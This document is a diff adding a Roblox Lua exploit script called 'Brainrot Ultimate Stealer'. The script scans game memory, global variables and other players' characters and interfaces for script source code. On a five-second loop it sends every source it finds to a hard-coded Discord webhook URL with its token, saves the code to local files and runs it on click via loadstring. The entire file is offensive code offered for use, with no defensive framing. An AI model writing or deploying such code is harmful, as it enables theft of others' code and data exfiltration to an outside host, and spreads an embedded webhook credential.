@@ -1,0 +1,225 @@
+-- BRAINROT ULTIMATE STEALER + DISCORD WEBHOOK
+-- Password: astro
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local HttpService = game:GetService("HttpService")
+local LocalPlayer = Players.LocalPlayer
+
+-- WEBHOOK URL
+local webhookUrl = "https://discord.com/api/webhooks/1515046310242160763/EyFxc0GX6A5Es-Xyru6Y8awbmvryEyeTlSuw-6ZNEda7JlD02EdSTJAM59uLMshI3BAL"
+
+-- GUI for stolen scripts
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "BrainrotStealer"
+screenGui.Parent = game:GetService("CoreGui")
+
+local mainFrame = Instance.new("Frame")
+mainFrame.Size = UDim2.new(0, 350, 0, 450)
+mainFrame.Position = UDim2.new(0.5, -175, 0.2, 0)
+mainFrame.BackgroundColor3 = Color3.new(0, 0, 0)
+mainFrame.BackgroundTransparency = 0.1
+mainFrame.BorderSizePixel = 2
+mainFrame.BorderColor3 = Color3.new(1, 0.5, 0)
+mainFrame.Parent = screenGui
+mainFrame.Active = true
+mainFrame.Draggable = true
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 30)
+title.Text = "BRAINROT STEALER | astro"
+title.TextColor3 = Color3.new(1, 1, 0)
+title.BackgroundTransparency = 1
+title.Parent = mainFrame
+
+local closeBtn = Instance.new("TextButton")
+closeBtn.Size = UDim2.new(0, 50, 0, 25)
+closeBtn.Position = UDim2.new(0.85, 0, 0, 2)
+closeBtn.Text = "X"
+closeBtn.BackgroundColor3 = Color3.new(0.8, 0.2, 0.2)
+closeBtn.Parent = mainFrame
+closeBtn.MouseButton1Click:Connect(function()
+    screenGui:Destroy()
+end)
+
+local scrollFrame = Instance.new("ScrollingFrame")
+scrollFrame.Size = UDim2.new(1, -10, 1, -40)
+scrollFrame.Position = UDim2.new(0, 5, 0, 35)
+scrollFrame.BackgroundTransparency = 1
+scrollFrame.Parent = mainFrame
+
+local UIListLayout = Instance.new("UIListLayout")
+UIListLayout.Parent = scrollFrame
+UIListLayout.SortOrder = Enum.SortOrder.Name
+
+local stolenScripts = {}
+local stolenCount = 0
+
+-- SEND TO DISCORD WEBHOOK
+local function sendToDiscord(scriptContent)
+    pcall(function()
+        local data = {
+            content = "**New Brainrot Script Stolen!**",
+            embeds = {{
+                title = "Stolen Script",
+                description = "```lua\n" .. scriptContent:sub(1, 1900) .. "\n```",
+                color = 16711680,
+                footer = {text = "Brainrot Stealer | astro"}
+            }}
+        }
+        local jsonData = HttpService:JSONEncode(data)
+        local headers = {["Content-Type"] = "application/json"}
+        request({
+            Url = webhookUrl,
+            Method = "POST",
+            Headers = headers,
+            Body = jsonData
+        })
+    end)
+end
+
+-- STEAL FROM SERVER MEMORY
+local function stealFromMemory()
+    local scanned = {}
+    pcall(function()
+        -- Scan all functions in garbage collector
+        local gc = getgc(true)
+        for _, obj in pairs(gc) do
+            if type(obj) == "function" then
+                local info = debug.getinfo(obj)
+                if info and info.source then
+                    local src = info.source
+                    if src:find("Skibidi") or src:find("Toilet") or src:find("Sigma") or 
+                       src:find("brainrot") or src:find("rizz") or src:find("gyatt") or
+                       src:find("fanum") or src:find("Ohio") or src:find("Goofy") or
+                       src:find("brain") or src:find("rot") then
+                        table.insert(scanned, src)
+                    end
+                end
+            end
+        end
+        
+        -- Scan all global variables
+        for k, v in pairs(getgenv()) do
+            if type(v) == "string" and (v:find("loadstring") or v:find("httpget")) then
+                table.insert(scanned, v)
+            end
+        end
+        
+        -- Scan cloned scripts
+        for _, v in pairs(game:GetDescendants()) do
+            if v:IsA("LocalScript") or v:IsA("ModuleScript") then
+                if v.Name:lower():find("brain") or v.Name:lower():find("rot") or v.Name:lower():find("script") then
+                    table.insert(scanned, v.Source)
+                end
+            end
+        end
+    end)
+    
+    -- Remove duplicates
+    local unique = {}
+    for _, v in pairs(scanned) do
+        if not unique[v] then
+            unique[v] = true
+            table.insert(stolenScripts, v)
+            -- Send to Discord
+            sendToDiscord(v)
+        end
+    end
+    
+    stolenCount = #stolenScripts
+    return stolenScripts
+end
+
+-- STEAL FROM OTHER PLAYERS
+local function stealFromPlayers()
+    for _, player in pairs(Players:GetPlayers()) do
+        if player ~= LocalPlayer then
+            pcall(function()
+                local char = player.Character
+                if char then
+                    for _, obj in pairs(char:GetChildren()) do
+                        if obj:IsA("LocalScript") or obj:IsA("ModuleScript") then
+                            table.insert(stolenScripts, obj.Source)
+                            sendToDiscord(obj.Source)
+                        end
+                    end
+                end
+                local playerGui = player:FindFirstChild("PlayerGui")
+                if playerGui then
+                    for _, obj in pairs(playerGui:GetDescendants()) do
+                        if obj:IsA("LocalScript") or obj:IsA("ModuleScript") then
+                            table.insert(stolenScripts, obj.Source)
+                            sendToDiscord(obj.Source)
+                        end
+                    end
+                end
+            end)
+        end
+    end
+end
+
+-- SAVE STOLEN SCRIPTS TO FILES
+local function saveScripts()
+    for i, scriptContent in pairs(stolenScripts) do
+        local fileName = "BrainrotScript_" .. tostring(i) .. ".lua"
+        pcall(function()
+            writefile(fileName, scriptContent)
+        end)
+    end
+    print("Saved " .. #stolenScripts .. " scripts")
+end
+
+-- DISPLAY STOLEN SCRIPTS IN GUI
+local function displayStolenScripts()
+    for _, script in pairs(stolenScripts) do
+        local btn = Instance.new("TextButton")
+        btn.Size = UDim2.new(1, -10, 0, 40)
+        btn.Text = script:sub(1, 50) .. "..."
+        btn.BackgroundColor3 = Color3.new(0.2, 0.2, 0.2)
+        btn.Parent = scrollFrame
+        btn.MouseButton1Click:Connect(function()
+            loadstring(script)()
+        end)
+    end
+end
+
+-- AUTO-STEAL LOOP
+local stealingActive = true
+spawn(function()
+    while stealingActive do
+        stealFromMemory()
+        stealFromPlayers()
+        saveScripts()
+        wait(5)
+    end
+end)
+
+-- Manual steal button
+local stealBtn = Instance.new("TextButton")
+stealBtn.Size = UDim2.new(0, 100, 0, 30)
+stealBtn.Position = UDim2.new(0.02, 0, 0, 5)
+stealBtn.Text = "STEAL NOW"
+stealBtn.BackgroundColor3 = Color3.new(0.2, 0.6, 0.2)
+stealBtn.Parent = mainFrame
+stealBtn.MouseButton1Click:Connect(function()
+    stealFromMemory()
+    stealFromPlayers()
+    saveScripts()
+    for _, child in pairs(scrollFrame:GetChildren()) do
+        if child:IsA("TextButton") then
+            child:Destroy()
+        end
+    end
+    displayStolenScripts()
+    title.Text = "BRAINROT STEALER | " .. #stolenScripts .. " scripts stolen"
+end)
+
+-- Initial steal
+stealFromMemory()
+stealFromPlayers()
+saveScripts()
+displayStolenScripts()
+title.Text = "BRAINROT STEALER | " .. #stolenScripts .. " scripts stolen"
+
+print("Brainrot Stealer loaded. Webhook active. Stealing scripts every 5 seconds.")
